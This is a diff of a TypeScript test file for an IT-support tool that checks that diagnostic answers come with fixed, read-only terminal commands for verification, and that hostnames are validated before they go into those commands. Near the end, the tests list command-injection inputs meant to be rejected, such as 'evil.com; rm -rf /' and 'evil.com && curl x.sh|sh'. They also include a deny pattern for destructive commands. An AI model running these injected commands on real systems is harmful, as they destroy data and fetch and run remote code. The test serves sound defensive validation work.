@@ -15,6 +15,7 @@ import {
   socketPortProbe, validatePublicHostname, type DnsResolverLike, type NetworkSummary, type PortProbe,
 } from '../apps/api/src/tier1-diagnostics.ts';
 import { domainsIn, planTier1 } from '../apps/api/src/tier1-ask.ts';
+import { verifyCommandForMetric, verifyCommandForTier1 } from '../apps/api/src/verify-command.ts';
 import { composeDeviceStatusAnswer, type DeviceStatusView } from '../apps/api/src/device-status-intent.ts';
 import { rootCauseDetailsSchema, type RootCauseDetails } from '../packages/shared/src/root-cause-telemetry.ts';
 import { signAgentTelemetryEnvelope } from '../packages/shared/src/agent-envelope.ts';
@@ -484,6 +485,8 @@ test('Ask AIIT runs Tier 1 diagnostics outside the model, offline, with repairAu
   assert.equal(isp.data.repairAuthorized, false);
   assert.equal(isp.data.escalate, true);
   assert.equal(bodies.length, 0, 'no model call');
+  assert.equal(isp.data.verifyCommand.platform, 'macos');
+  assert.match(isp.data.verifyCommand.command, /^GW=\$\(route -n get default/);
 
   // Two degraded devices elsewhere in the same unit turn this into an infrastructure verdict (counts only).
   for (const [index, peer] of [{ externalPacketLossPercent: 30 }, { gatewayReachable: false }].entries()) {
@@ -510,12 +513,14 @@ test('Ask AIIT runs Tier 1 diagnostics outside the model, offline, with repairAu
   assert.equal(dns.data.diagnosticReport.probe, 'diag.network.dns_troubleshoot');
   assert.match(dns.data.diagnosticReport.text, /MX \([\d.]+ ms\): 10 mx1\.acme-mail\.com/);
   assert.match(dns.data.diagnosticReport.text, /DMARC: present \(p=reject\)/);
+  assert.equal(dns.data.verifyCommand.command, 'dig +short A acme-mail.com && dig +short MX acme-mail.com && dig +short TXT acme-mail.com && dig +short TXT _dmarc.acme-mail.com');
   const mail = await ask('Email not sending to someone@acme-mail.com');
   assert.equal(mail.data.diagnosticReport.probe, 'diag.mail.port_bottleneck');
   assert.equal(mail.data.diagnosticReport.verdict, 'TCP_BLOCKED');
   assert.match(mail.data.answer, /port 587 is blocked/);
   assert.match(mail.data.diagnosticReport.text, /^587: TCP n\/a · greeting n\/a · TCP_BLOCKED$/m);
   assert.deepEqual(probed.filter(item => item.startsWith('probe:')).sort(), ['probe:25', 'probe:465', 'probe:587', 'probe:993']);
+  assert.match(mail.data.verifyCommand.command, /^nc -vz -w 3 [a-z0-9.-]+ 25 465 587 993$/);
   assert.equal(bodies.length, 0, 'no model call for any Tier 1 answer');
 
   // Printer: spooler stopped.
@@ -523,6 +528,7 @@ test('Ask AIIT runs Tier 1 diagnostics outside the model, offline, with repairAu
   const printer = await ask('My printer is not printing');
   assert.equal(printer.data.diagnosticReport.verdict, 'SPOOLER_STOPPED');
   assert.equal(printer.data.diagnosticReport.suggestedRepair.id, 'repair.printer.restart_spooler');
+  assert.equal(printer.data.verifyCommand.command, 'lpstat -r && lpstat -o');
 
   // Bug A: a network question that reaches the model never brings in the disk alert guide (disk is 95.5% full).
   const viaModel = await ask('amar net khub slow keno');
@@ -536,7 +542,65 @@ test('Ask AIIT runs Tier 1 diagnostics outside the model, offline, with repairAu
   assert.equal(ping.data.intent, 'DEVICE_STATUS');
   assert.equal(ping.data.metricFocus, 'network');
   assert.match(ping.data.answer, /Network: gateway 4\.2 ms · DNS 11\.5 ms/);
+  assert.deepEqual(ping.data.verifyCommand, verifyCommandForMetric('network', 'macos'));
+  const cpu = await ask('What is my CPU usage now?');
+  assert.equal(cpu.data.intent, 'DEVICE_STATUS');
+  assert.equal(cpu.data.verifyCommand.command, 'top -l 2 -n 5 -o cpu -stats pid,command,cpu | tail -n 15');
+  assert.equal(viaModel.data.verifyCommand, undefined, 'never on a model answer');
   assert.doesNotMatch(ping.data.answer, /disk|memory/i);
   const status = await ask('Check my device status');
   assert.match(status.data.answer, /disk|storage/i, 'the full status still lists every open alert');
+});
+
+// --- 4. Verify in Terminal commands -----------------------------------------------------------------------------------
+
+test('verifyCommandForMetric returns the fixed read-only command for every metric and platform', () => {
+  const expected: Record<string, Record<string, string>> = {
+    cpu: { macos: 'top -l 2 -n 5 -o cpu -stats pid,command,cpu | tail -n 15', linux: 'top -bn1 -o %CPU | head -n 15',
+      windows: 'Get-CimInstance Win32_Processor | Select-Object LoadPercentage' },
+    memory: { macos: 'vm_stat && sysctl vm.swapusage && top -l 1 -n 5 -o mem -stats pid,command,mem | tail -n 10',
+      linux: 'free -h && ps -eo pid,comm,%mem --sort=-%mem | head -n 6',
+      windows: 'Get-CimInstance Win32_OperatingSystem | Select-Object FreePhysicalMemory,TotalVisibleMemorySize' },
+    disk: { macos: 'df -h /', linux: 'df -h /', windows: 'Get-PSDrive -PSProvider FileSystem' },
+    network: {
+      macos: 'GW=$(route -n get default | awk \'/gateway:/{print $2}\'); ping -c 5 -i 0.2 "$GW"; ping -c 5 -i 0.2 1.1.1.1; dig google.com | grep "Query time:"',
+      linux: 'GW=$(ip route show default | awk \'{print $3; exit}\'); ping -c 5 -i 0.2 "$GW"; ping -c 5 -i 0.2 1.1.1.1; dig google.com | grep "Query time:"',
+      windows: 'Test-Connection 1.1.1.1 -Count 5; Measure-Command { Resolve-DnsName google.com }' },
+    all: { macos: 'top -l 1 -n 3 -o cpu -stats pid,command,cpu,mem | head -n 15 && vm_stat | head -n 6 && df -h /',
+      linux: 'uptime && free -h && df -h /', windows: 'Get-CimInstance Win32_Processor | Select-Object LoadPercentage; Get-PSDrive -PSProvider FileSystem' },
+  };
+  for (const [focus, byOs] of Object.entries(expected)) {
+    for (const [os, command] of Object.entries(byOs)) {
+      const result = verifyCommandForMetric(focus as 'cpu', os as 'macos');
+      assert.equal(result.command, command, `${focus}/${os}`);
+      assert.equal(result.platform, os);
+      assert.ok(result.label.length > 0);
+      assert.doesNotMatch(result.command, /\b(?:rm|sudo|kill|chmod|chown|mv|dd|mkfs|shutdown|reboot|Stop-|Remove-|Set-|Restart-)\b/);
+    }
+  }
+  assert.equal(verifyCommandForMetric('disk').platform, 'macos', 'macOS is the default');
+});
+
+test('verifyCommandForTier1 validates targets and never lets a hostname break out of the command', () => {
+  assert.deepEqual(verifyCommandForTier1('diag.network.slow_internet', 'linux')?.command, verifyCommandForMetric('network', 'linux').command);
+  assert.equal(verifyCommandForTier1('diag.network.dns_troubleshoot', 'macos', 'acme-mail.com')?.command,
+    'dig +short A acme-mail.com && dig +short MX acme-mail.com && dig +short TXT acme-mail.com && dig +short TXT _dmarc.acme-mail.com');
+  assert.equal(verifyCommandForTier1('diag.network.dns_troubleshoot', 'windows', 'Acme-Mail.com.')?.command,
+    'Resolve-DnsName acme-mail.com -Type A; Resolve-DnsName acme-mail.com -Type MX; Resolve-DnsName _dmarc.acme-mail.com -Type TXT');
+  assert.equal(verifyCommandForTier1('diag.mail.port_bottleneck', 'linux', 'smtp.acme-mail.com')?.command, 'nc -vz -w 3 smtp.acme-mail.com 25 465 587 993');
+  assert.equal(verifyCommandForTier1('diag.mail.port_bottleneck', 'macos', '93.184.216.34')?.command, 'nc -vz -w 3 93.184.216.34 25 465 587 993');
+  assert.equal(verifyCommandForTier1('diag.mail.port_bottleneck', 'windows', 'smtp.acme-mail.com')?.command,
+    '25,465,587,993 | ForEach-Object { Test-NetConnection -ComputerName smtp.acme-mail.com -Port $_ }');
+  for (const bad of ['evil.com; rm -rf /', 'evil.com && curl x.sh|sh', '$(id).com', '`id`.com', 'a.com\nrm -rf /', '127.0.0.1', '10.0.0.5', '192.168.1.1',
+    'localhost', 'mail.internal', 'printer.local', '', null, undefined]) {
+    assert.equal(verifyCommandForTier1('diag.network.dns_troubleshoot', 'macos', bad as string), null, `dns ${String(bad)}`);
+    assert.equal(verifyCommandForTier1('diag.mail.port_bottleneck', 'macos', bad as string), null, `mail ${String(bad)}`);
+  }
+  assert.equal(verifyCommandForTier1('diag.network.dns_troubleshoot', 'macos', '93.184.216.34'), null, 'DNS lookups need a name');
+  assert.equal(verifyCommandForTier1('diag.printer.spooler', 'macos')?.command, 'lpstat -r && lpstat -o');
+  assert.equal(verifyCommandForTier1('diag.printer.spooler', 'windows')?.command, 'Get-Service Spooler; (Get-PrintJob -PrinterName *).Count');
+  assert.equal(verifyCommandForTier1('diag.audio.service', 'macos')?.command, 'pgrep -x coreaudiod && echo "coreaudiod running"');
+  assert.equal(verifyCommandForTier1('diag.audio.service', 'linux')?.command, 'systemctl --user status pipewire pulseaudio --no-pager');
+  assert.equal(verifyCommandForTier1('diag.audio.service', 'windows')?.command, 'Get-Service Audiosrv');
+  assert.equal(verifyCommandForTier1('diag.unknown', 'macos'), null);
 });
